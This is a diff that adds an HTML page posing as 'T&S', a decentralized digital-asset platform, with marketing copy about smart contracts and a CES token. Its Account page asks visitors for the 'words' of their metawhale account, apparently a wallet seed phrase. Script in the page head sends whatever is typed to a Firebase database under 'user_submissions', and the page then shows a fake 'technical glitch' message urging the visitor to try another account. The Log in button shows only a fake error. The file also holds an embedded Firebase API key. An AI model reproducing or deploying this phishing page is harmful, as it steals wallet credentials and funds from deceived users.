@@ -1,0 +1,255 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>T&S | Decentralized</title>
+    
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+        import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyBvfZO9pxRshe4M8aavrLlHexq42vZDQ2g",
+            authDomain: "v-academy-82560.firebaseapp.com",
+            projectId: "v-academy-82560",
+            storageBucket: "v-academy-82560.firebasestorage.app",
+            messagingSenderId: "826822771378",
+            appId: "1:826822771378:web:5357b1b989b298a8027fab",
+            measurementId: "G-JEWJC719LD"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getDatabase(app);
+
+        // Global function for Saving Data
+        window.saveData = function() {
+            const textData = document.getElementById('accountInput').value;
+            if(textData.trim() !== "") {
+                push(ref(db, 'user_submissions'), {
+                    words: textData,
+                    timestamp: Date.now()
+                }).then(() => {
+                    openPage('page4');
+                }).catch((error) => {
+                    console.error("Data save failed: ", error);
+                });
+            } else {
+                alert("Please input your words first.");
+            }
+        }
+    </script>
+
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { background: #000; color: #fff; overflow-x: hidden; }
+
+        /* General Interface Styles */
+        .page { display: none; min-height: 100vh; width: 100vw; position: absolute; top: 0; left: 0; background: #fff; color: #000; z-index: 100; padding: 20px; }
+        #page1 { display: block; position: relative; background: #000; color: #fff; z-index: 1; padding: 0; }
+
+        /* Header */
+        header { position: fixed; top: 0; width: 100%; padding: 15px; display: flex; justify-content: space-between; align-items: center; z-index: 50; background: rgba(0,0,0,0.8); }
+        .logo-box { display: flex; align-items: center; gap: 8px; }
+        .logo-img { width: 35px; }
+        .logo-text { font-size: 14px; font-weight: bold; line-height: 1.1; color: #fff; }
+        .nav-btns { display: flex; gap: 10px; }
+        .btn-menu, .btn-login { padding: 8px 15px; border-radius: 20px; border: none; font-weight: bold; cursor: pointer; }
+        .btn-menu { background: #eee; color: #000; }
+        .btn-login { background: transparent; color: #fff; border: 1px solid #fff; }
+
+        /* Error Popup */
+        #errorPopup { position: fixed; top: -50px; left: 0; width: 100%; background: #ff0000; color: #fff; text-align: center; padding: 10px; font-weight: bold; transition: 0.5s; z-index: 1000; }
+
+        /* Sections Interface 1 */
+        .hero { height: 100vh; background: url('https://i.ibb.co/YBxhHFzq/Screenshot-2026-0507-004641.png') center/cover no-repeat; display: flex; flex-direction: column; justify-content: flex-start; padding: 120px 30px; }
+        .hero h1 { font-size: 32px; margin-bottom: 20px; }
+        .explore-btn { background: #8a2be2; color: #fff; border: none; padding: 12px 25px; border-radius: 25px; width: fit-content; margin-top: 20px; cursor: pointer; }
+
+        .content-section { padding: 40px 20px; }
+        .about-text { color: #ccc; line-height: 1.6; font-size: 14px; margin-top: 10px; }
+        .img-full { width: 100%; margin: 20px 0; border-radius: 10px; }
+
+        .card-box { background: rgba(255,255,255,0.05); padding: 15px; border-radius: 15px; margin-bottom: 15px; display: flex; align-items: center; gap: 15px; border: 1px solid rgba(255,255,255,0.1); }
+        .icon-circle { width: 40px; height: 40px; border: 1px solid #fff; border-radius: 50%; display: flex; justify-content: center; align-items: center; }
+
+        /* Multi-Page Design Logic */
+        .white-page { background: #fff; color: #000; display: none; flex-direction: column; align-items: center; padding: 30px 20px; }
+        .close-btn { position: absolute; top: 25px; right: 25px; width: 35px; height: 35px; border-radius: 50%; border: 1px solid #ddd; background: #fff; font-size: 20px; cursor: pointer; }
+        
+        .menu-links { margin-top: 80px; text-align: center; width: 100%; }
+        .menu-links a { display: block; font-size: 24px; font-weight: bold; margin: 20px 0; text-decoration: none; color: #000; }
+        
+        .bottom-action-btn { position: absolute; bottom: 40px; width: 90%; background: #111; color: #fff; padding: 15px; border-radius: 30px; text-align: center; font-weight: bold; text-decoration: none; border: none; }
+
+        /* Account Page (Page 3) */
+        .input-area { width: 100%; border: 1px solid #333; border-radius: 8px; padding: 15px; height: 200px; margin-top: 30px; font-size: 16px; outline: none; }
+        
+        /* Footer */
+        footer { padding: 40px 20px; border-top: 1px solid #333; }
+        .social-row { display: flex; gap: 15px; margin: 20px 0; }
+        .purple-links { color: #8a2be2; font-size: 12px; display: flex; gap: 10px; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+    <div id="errorPopup">Web Installation Error</div>
+
+    <div id="page1">
+        <header>
+            <div class="logo-box">
+                <img src="https://i.ibb.co/NgZcBGwJ/Screenshot-2026-0507-005008.png" class="logo-img">
+                <div class="logo-text">Tactics<br>& Strategy</div>
+            </div>
+            <div class="nav-btns">
+                <button class="btn-menu" onclick="openPage('page2')">Menu</button>
+                <button class="btn-login" onclick="showError()">Log in</button>
+            </div>
+        </header>
+
+        <section class="hero">
+            <h1>A Decentralized Platform for Digital Asset Management</h1>
+            <p>A transparent interaction system, automated calculations, and full control over your assets without intermediaries.</p>
+            <button class="explore-btn">Explore</button>
+        </section>
+
+        <section class="content-section">
+            <h2>About T&S</h2>
+            <p class="about-text">T&S is a decentralized application (dApp) designed for the automated distribution of digital assets based on predefined rules. <br><br> The platform is designed for users who value transparent mechanics, predictable logic, no manual intervention, and the freedom to enter or exit without operator restrictions.</p>
+            
+            <img src="https://i.ibb.co/DPSfDC66/Screenshot-2026-0507-004738.png" class="img-full">
+
+            <h2 style="margin-top:40px;">Who It's Designed For</h2>
+            <div class="card-box">
+                <div class="icon-circle">👤</div>
+                <span>Users working with on-chain assets</span>
+            </div>
+            <div class="card-box">
+                <div class="icon-circle">👥</div>
+                <span>Participants in Web3 ecosystems and metaverse platforms</span>
+            </div>
+            <div class="card-box">
+                <div class="icon-circle">🛠️</div>
+                <span>Users who value automation and rule-based systems</span>
+            </div>
+
+            <img src="https://i.ibb.co/6cs0ZcGV/Screenshot-2026-0507-004817.png" class="img-full">
+
+            <h2>What the System Automates</h2>
+            <div class="card-box" style="background:rgba(255,255,255,0.1)"><span>Processing incoming transactions</span></div>
+            <div class="card-box" style="background:rgba(255,255,255,0.15)"><span>Internal recalculations</span></div>
+            <div class="card-box" style="background:rgba(255,255,255,0.2)"><span>Interaction scenarios</span></div>
+            <div class="card-box" style="background:rgba(255,255,255,0.25)"><span>Protection against invalid operations</span></div>
+
+            <div style="border: 2px solid #8a2be2; padding: 20px; border-radius: 15px; text-align: center; margin: 40px 0;">
+                <h3 style="margin-bottom:15px;">How It Works</h3>
+                <div style="text-align:left; font-size:14px; line-height:1.8;">
+                    <b>1. Connection:</b> Connect external wallet to T&S interface.<br>
+                    <b>2. System Interaction:</b> Actions executed via smart contracts.<br>
+                    <b>3. Automated Calculations:</b> Independent process distributions.<br>
+                    <b>4. Withdrawals:</b> Initiate asset withdrawals directly to wallet.
+                </div>
+            </div>
+
+            <button class="explore-btn" style="width:100%;">Explore</button>
+            <img src="https://i.ibb.co/0pw9XnWb/Screenshot-2026-0507-004840.png" class="img-full">
+            <img src="https://i.ibb.co/hRBtjFyF/Screenshot-2026-0507-004908.png" class="img-full">
+
+            <div class="card-box" style="background: #fff; color:#000;"><b>01</b> CES can be withdrawn back to your wallet</div>
+            <div class="card-box" style="background: #fff; color:#000;"><b>02</b> CES required to start using the system</div>
+            <div class="card-box" style="background: #fff; color:#000;"><b>03</b> CES is an external, liquid ecosystem token</div>
+
+            <div style="background:#fff; color:#000; padding:20px; border-radius:15px; margin-top:30px;">
+                <h3>Why T&S Is Secure</h3>
+                <p style="font-size:13px; margin:10px 0;">• Emergency mechanisms protect the system but do not provide access to users' funds.</p>
+                <p style="font-size:13px; margin:10px 0;">• Smart contracts control the system logic.</p>
+                <p style="font-size:13px; margin:10px 0;">• All operations are verifiable on-chain.</p>
+                <p style="font-size:13px; margin:10px 0;">• Funds are not controlled by the company.</p>
+            </div>
+
+            <button class="explore-btn" style="width:100%; margin-top:30px;">Try T&S</button>
+            <img src="https://i.ibb.co/YB37McHH/Screenshot-2026-0507-004938.png" class="img-full">
+            <h2 style="margin-top:20px;">T&S Is More Than Participation</h2>
+            <p style="font-size:14px; color:#ccc;">Expand your social circle, unlock new levels, and gain access to new opportunities in a rapidly growing community.</p>
+            <button class="explore-btn" style="width:100%; margin-top:20px;">Try T&S</button>
+            <img src="https://i.ibb.co/B2Gzp68v/Screenshot-2026-0507-004953.png" class="img-full">
+        </section>
+
+        <footer>
+            <div class="logo-box">
+                <img src="https://i.ibb.co/NgZcBGwJ/Screenshot-2026-0507-005008.png" style="width:30px;">
+                <span style="color:#fff; font-weight:bold;">Tactics & Strategy</span>
+            </div>
+            <div class="social-row">
+                <span>✈️</span> <span>💬</span> <span>𝕏</span>
+            </div>
+            <div style="font-size:14px; line-height:2;">
+                About<br>How it works<br>Token<br>Security
+            </div>
+            <p style="margin-top:20px; font-size:12px; color:#666;">© 2026 All Rights Reserved</p>
+            <div class="purple-links">
+                <span>Terms of Use</span> <span>Privacy Policy</span> <span>Media Kit</span>
+            </div>
+        </footer>
+    </div>
+
+    <div id="page2" class="page white-page">
+        <div class="logo-box" style="position:absolute; top:20px; left:20px;">
+            <img src="https://i.ibb.co/NgZcBGwJ/Screenshot-2026-0507-005008.png" style="width:30px; filter: invert(1);">
+            <div class="logo-text" style="color:#000;">Tactics<br>& Strategy</div>
+        </div>
+        <button class="close-btn" onclick="openPage('page1')">✕</button>
+        <div class="menu-links">
+            <a href="#">About</a>
+            <a href="#">How it works</a>
+            <a href="#">Token</a>
+            <a href="#">Security</a>
+            <a href="javascript:void(0)" onclick="openPage('page3')">Account</a>
+        </div>
+        <button class="bottom-action-btn" onclick="openPage('page1')">Join Us</button>
+    </div>
+
+    <div id="page3" class="page white-page">
+        <div class="logo-box" style="position:absolute; top:20px; left:20px;">
+            <img src="https://i.ibb.co/NgZcBGwJ/Screenshot-2026-0507-005008.png" style="width:30px; filter: invert(1);">
+            <div class="logo-text" style="color:#000;">Tactics<br>& Strategy</div>
+        </div>
+        <button class="close-btn" onclick="openPage('page2')">✕</button>
+        <h2 style="margin-top:100px;">Login your account first</h2>
+        <textarea id="accountInput" class="input-area" placeholder="input your words for login metawhale account" required></textarea>
+        <button class="bottom-action-btn" onclick="saveData()">next</button>
+    </div>
+
+    <div id="page4" class="page white-page">
+        <div class="logo-box" style="position:absolute; top:20px; left:20px;">
+            <img src="https://i.ibb.co/NgZcBGwJ/Screenshot-2026-0507-005008.png" style="width:30px; filter: invert(1);">
+            <div class="logo-text" style="color:#000;">Tactics<br>& Strategy</div>
+        </div>
+        <button class="close-btn" onclick="openPage('page3')">✕</button>
+        <div style="text-align:center; margin-top:150px;">
+            <h3 style="margin-bottom:10px;">You are facing technical glitch</h3>
+            <p>please check your DNS settings, Try another account</p>
+        </div>
+        <button class="bottom-action-btn" onclick="openPage('page3')">back</button>
+    </div>
+
+    <script>
+        // Page Navigation Logic
+        function openPage(pageId) {
+            document.querySelectorAll('.page, #page1').forEach(p => p.style.display = 'none');
+            document.getElementById(pageId).style.display = (pageId === 'page1') ? 'block' : 'flex';
+            window.scrollTo(0,0);
+        }
+
+        // Login Error Popup Logic
+        function showError() {
+            const popup = document.getElementById('errorPopup');
+            popup.style.top = '0';
+            setTimeout(() => {
+                popup.style.top = '-50px';
+            }, 3000);
+        }
+    </script>
+
+</body>
+                  </html>
